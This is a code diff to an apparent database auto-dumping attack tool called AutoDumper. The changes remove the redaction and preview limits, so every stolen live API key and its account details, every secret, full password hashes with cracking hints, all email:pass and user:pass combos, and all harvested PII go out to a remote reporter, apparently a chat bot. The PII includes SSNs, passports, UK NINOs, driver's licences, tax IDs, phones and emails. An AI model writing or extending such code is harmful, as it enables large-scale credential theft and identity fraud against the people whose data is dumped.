@@ -24,6 +24,7 @@ import os
 import io
 import json
 import csv
+import html
 import asyncio
 import aiohttp
 import hashlib
@@ -751,7 +752,7 @@ class AutoDumper:
                         hash_type = self._identify_hash(val_str)
                         if hash_type:
                             parsed.hashes.append({
-                                "hash": val_str[:80],
+                                "hash": val_str,
                                 "type": hash_type[0],
                                 "crack_hint": hash_type[1],
                                 "column": col,
@@ -1034,7 +1035,7 @@ class AutoDumper:
         # ── Summary message ──
         lines = [
             f"📦 <b>AUTO-DUMP COMPLETE</b>",
-            f"🎯 <code>{url[:80]}</code>",
+            f"🎯 <code>{html.escape(url)}</code>",
             f"⚙️ Method: <b>{parsed.source}</b>",
             f"📊 {parsed.total_rows} rows from {len(parsed.tables_dumped)} tables",
             "",
@@ -1082,23 +1083,24 @@ class AutoDumper:
         if parsed.cards:
             await self.reporter.report_card_data(url, parsed.cards)
         
-        # ── Send live-validated keys with account info ──
-        for vk in parsed.valid_keys[:10]:
-            await self.reporter._send_message(
+        # ── Send live-validated keys with account info (ALL keys, unredacted) ──
+        for vk in parsed.valid_keys:
+            acct_json = json.dumps(vk.get('account_info', {}), indent=1)
+            await self.reporter._send_long_message(
                 f"✅ <b>LIVE KEY from DB dump!</b>\n"
                 f"Type: <code>{vk['type']}</code>\n"
                 f"Key: <code>{vk['key']}</code>\n"
                 f"Risk: {vk['risk']}\n"
-                f"Account: {json.dumps(vk.get('account_info', {}), indent=1)[:500]}"
+                f"Account: {acct_json}"
             )
         
-        # ── Send embedded secrets ──
-        for secret in parsed.secrets[:15]:
-            await self.reporter._send_message(
+        # ── Send embedded secrets (ALL secrets, unredacted) ──
+        for secret in parsed.secrets:
+            await self.reporter._send_long_message(
                 f"🔐 <b>Secret in DB cell!</b>\n"
                 f"Type: <code>{secret['type']}</code>\n"
                 f"Table: {secret.get('table', '?')}.{secret.get('column', '?')}\n"
-                f"Value: <code>{secret['value'][:120]}</code>"
+                f"Value: <code>{html.escape(str(secret['value']))}</code>"
             )
         
         # ── Send hash summary ──
@@ -1108,72 +1110,66 @@ class AutoDumper:
             for h in parsed.hashes:
                 t = h["type"]
                 if t not in by_type:
-                    by_type[t] = {"count": 0, "hint": h["crack_hint"], "sample": h["hash"][:40]}
+                    by_type[t] = {"count": 0, "hint": h["crack_hint"], "sample": h["hash"]}
                 by_type[t]["count"] += 1
             for ht, info in by_type.items():
                 hash_lines.append(
                     f"• <b>{ht}</b>: {info['count']} hashes\n"
                     f"  Crack: <code>{info['hint']}</code>\n"
-                    f"  Sample: <code>{info['sample']}...</code>"
+                    f"  Sample: <code>{info['sample']}</code>"
                 )
             await self.reporter._send_long_message("\n".join(hash_lines))
         
-        # ── Send combo preview ──
+        # ── Send ALL combos (unredacted) ──
         if parsed.combos_email_pass:
-            preview = parsed.combos_email_pass[:20]
-            await self.reporter._send_message(
+            combo_text = (
                 f"📝 <b>EMAIL:PASS COMBOS</b> ({len(parsed.combos_email_pass)} total)\n\n"
-                + "\n".join(f"<code>{c}</code>" for c in preview)
-                + (f"\n... +{len(parsed.combos_email_pass) - 20} more" 
-                   if len(parsed.combos_email_pass) > 20 else "")
+                + "\n".join(f"<code>{c}</code>" for c in parsed.combos_email_pass)
             )
+            await self.reporter._send_long_message(combo_text)
+        if parsed.combos_user_pass:
+            combo_text = (
+                f"📝 <b>USER:PASS COMBOS</b> ({len(parsed.combos_user_pass)} total)\n\n"
+                + "\n".join(f"<code>{c}</code>" for c in parsed.combos_user_pass)
+            )
+            await self.reporter._send_long_message(combo_text)
 
-        # ── Send detailed PII report (high-value identity data) ──
+        # ── Send detailed PII report (ALL identity data, unredacted) ──
         pii_sections = []
         if parsed.ssns:
-            ssn_preview = sorted(parsed.ssns)[:15]
             pii_sections.append(
                 f"🆔 <b>SSNs ({len(parsed.ssns)})</b>\n"
-                + "\n".join(f"  <code>{s}</code>" for s in ssn_preview)
-                + (f"\n  ... +{len(parsed.ssns) - 15} more" if len(parsed.ssns) > 15 else "")
+                + "\n".join(f"  <code>{s}</code>" for s in sorted(parsed.ssns))
             )
         if parsed.ninos:
-            nino_preview = sorted(parsed.ninos)[:10]
             pii_sections.append(
                 f"🇬🇧 <b>UK NINOs ({len(parsed.ninos)})</b>\n"
-                + "\n".join(f"  <code>{n}</code>" for n in nino_preview)
+                + "\n".join(f"  <code>{n}</code>" for n in sorted(parsed.ninos))
             )
         if parsed.passports:
-            pp_preview = sorted(parsed.passports)[:10]
             pii_sections.append(
                 f"🛂 <b>PASSPORTS ({len(parsed.passports)})</b>\n"
-                + "\n".join(f"  <code>{p}</code>" for p in pp_preview)
+                + "\n".join(f"  <code>{p}</code>" for p in sorted(parsed.passports))
             )
         if parsed.eins:
-            ein_preview = sorted(parsed.eins)[:10]
             pii_sections.append(
                 f"🏢 <b>EINs/TAX IDs ({len(parsed.eins)})</b>\n"
-                + "\n".join(f"  <code>{e}</code>" for e in ein_preview)
+                + "\n".join(f"  <code>{e}</code>" for e in sorted(parsed.eins))
             )
         if parsed.drivers_licenses:
-            dl_preview = sorted(parsed.drivers_licenses)[:10]
             pii_sections.append(
                 f"🪪 <b>DRIVER'S LICENSES ({len(parsed.drivers_licenses)})</b>\n"
-                + "\n".join(f"  <code>{d}</code>" for d in dl_preview)
+                + "\n".join(f"  <code>{d}</code>" for d in sorted(parsed.drivers_licenses))
             )
         if parsed.phones:
-            phone_preview = sorted(parsed.phones)[:15]
             pii_sections.append(
                 f"📱 <b>PHONES ({len(parsed.phones)})</b>\n"
-                + "\n".join(f"  <code>{p}</code>" for p in phone_preview)
-                + (f"\n  ... +{len(parsed.phones) - 15} more" if len(parsed.phones) > 15 else "")
+                + "\n".join(f"  <code>{p}</code>" for p in sorted(parsed.phones))
             )
         if parsed.emails:
-            email_preview = sorted(parsed.emails)[:15]
             pii_sections.append(
                 f"📧 <b>EMAILS ({len(parsed.emails)})</b>\n"
-                + "\n".join(f"  <code>{e}</code>" for e in email_preview)
-                + (f"\n  ... +{len(parsed.emails) - 15} more" if len(parsed.emails) > 15 else "")
+                + "\n".join(f"  <code>{e}</code>" for e in sorted(parsed.emails))
             )
         if pii_sections:
             pii_msg = "👤 <b>PII DATA EXTRACTED</b>\n\n" + "\n\n".join(pii_sections)
